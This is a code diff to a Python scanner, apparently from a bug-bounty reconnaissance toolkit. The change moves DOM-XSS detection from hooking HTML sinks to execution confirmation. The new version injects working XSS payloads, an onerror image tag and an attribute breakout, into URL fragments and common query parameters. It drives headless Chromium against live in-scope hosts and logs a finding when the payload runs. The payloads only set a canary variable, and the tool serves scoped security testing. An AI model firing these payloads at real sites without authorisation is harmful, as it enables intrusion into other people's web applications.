@@ -1,16 +1,13 @@
 #!/usr/bin/env python3
-"""DOM-XSS lane (slow but real) — headless browser, source->sink confirmation.
+"""DOM-XSS lane (slow but real) — headless browser, EXECUTION-confirmed.
 
-nuclei's headless hook did not fire reliably in this environment, so DOM-XSS is
-done on watch's own Playwright/Chromium stack. For each in-scope live host it:
-  1. installs an init-script hook that overrides the dangerous HTML sinks
-     (innerHTML/outerHTML/document.write/insertAdjacentHTML/eval/Function);
-  2. loads the page with a unique tag-shaped marker in the fragment
-     (location.hash) and in common query parameters;
-  3. reports ONLY when that raw marker reaches a sink via the page's own JS.
-If the app HTML-encodes the input, the sink receives &lt;... instead, so encoded
-reflection never matches — this confirms a real client-side source->sink flow,
-not mere reflection. Zero execution-less false positives by construction.
+For each in-scope live host / parameterised URL it opens a headless Chromium page
+and injects an executing payload (`<img src=x onerror=window.__xss='<canary>'>`)
+into the fragment (location.hash) and common query parameters. It reports ONLY
+when the payload's JavaScript actually runs — i.e. `window.__xss` becomes the
+unique canary. Markup that reaches a DOM sink but never executes (inert/detached
+context, sanitised handlers, or CSP-blocked) is NOT reported: execution is the
+oracle, so there are no "reached a sink but does not fire" false positives.
 
   python3 scripts/xss_dom_run.py --max-minutes 20
 """
@@ -27,34 +24,21 @@ from utils.recon import (  # noqa: E402
     Deadline, alert, env_int, host_of, in_scope, log, meets_floor, scope_index,
 )
 
-SINKS = "innerHTML/outerHTML/document.write/insertAdjacentHTML/eval"
+# Each payload sets window.__xss to the canary when its handler fires. Two shapes:
+# a bare element (for element-context innerHTML sinks) and an attribute breakout.
+EXEC_PAYLOADS = (
+    "<img src=x onerror=window.__xss='{c}'>",
+    "\"><img src=x onerror=window.__xss='{c}'>",
+)
 
 
 def _canary():
     return "x" + "".join(random.choice(string.ascii_lowercase + string.digits) for _ in range(7))
 
 
-def _hook_js(marker):
-    # IIFE so it actually runs as an init script; overrides sinks to record when
-    # the raw marker (a tag) reaches them.
-    return r"""(() => {
-      window.__dx = [];
-      var M = "<svg" + %r;
-      var log = function(s, v){ try { if ((""+v).indexOf(M) !== -1) window.__dx.push("sink:"+s); } catch(e){} };
-      try { var s = Object.getOwnPropertyDescriptor(Element.prototype,'innerHTML').set;
-        Object.defineProperty(Element.prototype,'innerHTML',{set:function(v){log('innerHTML',v);return s.call(this,v);}}); } catch(e){}
-      try { var so = Object.getOwnPropertyDescriptor(Element.prototype,'outerHTML').set;
-        Object.defineProperty(Element.prototype,'outerHTML',{set:function(v){log('outerHTML',v);return so.call(this,v);}}); } catch(e){}
-      try { var odw = document.write; document.write = function(v){log('document.write',v);return odw.apply(document,arguments);}; } catch(e){}
-      try { var oi = Element.prototype.insertAdjacentHTML; Element.prototype.insertAdjacentHTML = function(p,v){log('insertAdjacentHTML',v);return oi.apply(this,arguments);}; } catch(e){}
-      try { var oe = window.eval; window.eval = function(v){log('eval',v);return oe.call(window,v);}; } catch(e){}
-    })()""" % (marker,)
-
-
 def _targets(index, limit, deadline):
     """In-scope live HTML hosts (+ parameterised URLs), deduped per host+path."""
     seen, out = set(), []
-    # parameterised URLs first (query-source DOM sinks), then live host roots (hash-source)
     for row in (Urls.objects(params__ne=[]).only("program_name", "url", "subdomain", "params", "path")
                 .no_cache().batch_size(128)):
         if deadline.expired() or len(out) >= limit:
@@ -88,6 +72,25 @@ def _targets(index, limit, deadline):
     return out
 
 
+def _probe_urls(base, params):
+    """Yield (url, canary) execution probes for one target."""
+    out = []
+    points = [("hash", None)]
+    for pname in (params or ["q", "search", "id", "s", "redirect"])[:5]:
+        points.append(("param", pname))
+    for kind, pname in points:
+        c = _canary()
+        for tmpl in EXEC_PAYLOADS:
+            payload = tmpl.format(c=c)
+            if kind == "hash":
+                url = f"{base}#{payload}"
+            else:
+                sep = "&" if "?" in base else "?"
+                url = f"{base}{sep}{pname}={payload}"
+            out.append((url, c))
+    return out
+
+
 def run(max_minutes, max_urls, nav_timeout):
     from playwright.sync_api import sync_playwright
     deadline = Deadline(max_minutes)
@@ -100,35 +103,25 @@ def run(max_minutes, max_urls, nav_timeout):
         for program, base, params in targets:
             if deadline.expired():
                 break
-            # Build (url, canary) probes. Each probe injects "<svg{canary}>"; the
-            # hook is given {canary} and matches when raw "<svg{canary}" hits a sink.
-            probes = []
-            for frag in ("#", "#/"):                      # hash source (host-level)
-                c = _canary()
-                probes.append((f"{base}{frag}<svg{c}>", c))
-            for pname in (params or ["q", "search", "id", "s", "redirect"])[:5]:
-                c = _canary()
-                sep = "&" if "?" in base else "?"
-                probes.append((f"{base}{sep}{pname}=<svg{c}>", c))
-            for url, marker in probes:
-                if deadline.expired():
+            fired = False
+            for url, canary in _probe_urls(base, params):
+                if deadline.expired() or fired:
                     break
                 page = browser.new_page()
                 try:
-                    page.add_init_script(_hook_js(marker))
+                    page.add_init_script("window.__xss = null;")
                     page.goto(url, wait_until="load", timeout=nav_timeout * 1000)
-                    page.wait_for_timeout(500)
-                    dx = page.evaluate("() => (window.__dx || [])")
+                    page.wait_for_timeout(800)
+                    got = page.evaluate("() => window.__xss")
                 except Exception:
-                    dx = []
+                    got = None
                 finally:
                     try:
                         page.close()
                     except Exception:
                         pass
                 totals["navigations"] += 1
-                if dx:
-                    sinks = ",".join(sorted(set(dx)))
+                if got == canary:
                     is_new = upsert_finding({
                         "program_name": program,
                         "target": url,
@@ -136,14 +129,15 @@ def run(max_minutes, max_urls, nav_timeout):
                         "name": "dom-xss",
                         "severity": "high",
                         "matched": url,
-                        "extra": {"sinks": sinks, "vector": url,
-                                  "note": "URL-sourced marker reached a DOM HTML sink"},
+                        "extra": {"vector": url, "oracle": "execution",
+                                  "note": "injected payload executed in the page (window.__xss set)"},
                     })
                     if is_new:
                         totals["findings"] += 1
                         if meets_floor("high"):
-                            alert(f"[xss-dom] HIGH DOM-XSS · {sinks} · {url}")
-                    break  # one confirmed vector per target is enough
+                            alert(f"[xss-dom] HIGH DOM-XSS (executed) · {url}")
+                    fired = True  # one confirmed vector per target is enough
+            # fired flag ends the probe loop for this target
         browser.close()
     log(f"=== DOM-XSS: {totals['navigations']} navigations, {totals['findings']} new findings "
         f"across {totals['targets']} targets ===")
@@ -151,7 +145,7 @@ def run(max_minutes, max_urls, nav_timeout):
 
 
 def main():
-    ap = argparse.ArgumentParser(description="DOM-XSS lane (headless, source->sink)")
+    ap = argparse.ArgumentParser(description="DOM-XSS lane (headless, execution-confirmed)")
     ap.add_argument("--max-minutes", type=float, default=None)
     ap.add_argument("--max-urls", type=int, default=env_int("XSS_DOM_MAX_URLS", 150))
     ap.add_argument("--nav-timeout", type=int, default=env_int("XSS_DOM_NAV_TIMEOUT", 15))
